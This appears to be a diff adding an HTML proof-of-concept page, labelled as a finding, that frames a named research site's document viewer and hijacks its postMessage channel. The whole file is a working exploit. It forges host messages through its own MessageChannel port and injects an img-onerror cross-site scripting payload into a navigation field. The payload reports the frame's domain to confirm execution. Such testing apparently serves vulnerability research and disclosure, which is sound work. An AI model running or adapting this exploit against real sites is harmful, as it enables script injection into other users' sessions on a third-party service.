@@ -1,0 +1,34 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>dv frame attrs test (finding 20657)</title>
+<style>body{font:13px monospace}#log{white-space:pre-wrap;border:1px solid #888;padding:6px;height:260px;overflow:auto}iframe{width:900px;height:300px;border:1px solid #0a0}</style>
+</head><body>
+<h3>Can a cross-origin framer supply data-id / data-enable-document-pages?</h3>
+<div id="log"></div>
+<iframe id="f" data-id="SSRFS-00-128799fb35b46a8d5e115f3be0399193" data-enable-document-pages="true" data-mode="private"
+ src="https://research.alpha-sense.com/document-viewer/b10bbd8bdf9c73cc4a8bd43984d9945de510897f/index.html?feature_flag_tablex=on#dv-plugins=1"></iframe>
+<script>
+var L=document.getElementById('log');
+function log(s){L.textContent+=s+"\n";L.scrollTop=L.scrollHeight;}
+var mc=new MessageChannel(), sent=false;
+mc.port1.onmessage=function(e){log('PORT reply <- '+JSON.stringify(e.data));};
+window.addEventListener('message',function(e){
+  if(typeof e.data==='string'){log('STRING <- '+e.data);return;}
+  log('window message <- '+JSON.stringify(e.data));
+  if(e.data&&e.data.type==='dv-viewer-ready'&&!sent){
+    sent=true;
+    document.getElementById('f').contentWindow.postMessage({type:'dv-channel-init'},'*',[mc.port2]);
+    log('--> posted dv-channel-init with my own port');
+    setTimeout(function(){
+      mc.port1.postMessage({type:'HOST_DOCUMENT_INFO',value:{docId:'SSRFS-00-128799fb35b46a8d5e115f3be0399193',title:'t',pages:60}});
+      mc.port1.postMessage({type:'HOST_USER_CAPABILITIES',value:{clientId:'zqclient',featureFlags:[]}});
+      log('--> sent HOST_DOCUMENT_INFO + HOST_USER_CAPABILITIES');
+      setTimeout(function(){
+        mc.port1.postMessage({type:'HOST_NAVIGATE_TO_TARGET',value:{requestId:'zqchk2',docId:'SSRFS-00-128799fb35b46a8d5e115f3be0399193',viewId:'zqv2',source:'host',timeoutMs:4000,target:{kind:'statement',statementId:'zqs2',page:1,highlight:'target_sentence',text:'<img src=x onerror="parent.postMessage(\'PAYLOAD-FIRED-ON-\'+document.domain,\'*\')">SOUTH AFRICA'}}});
+        log('--> sent HOST_NAVIGATE_TO_TARGET with img-onerror payload in target.text');
+      },2500);
+    },500);
+  }
+},false);
+</script>
+</body></html>
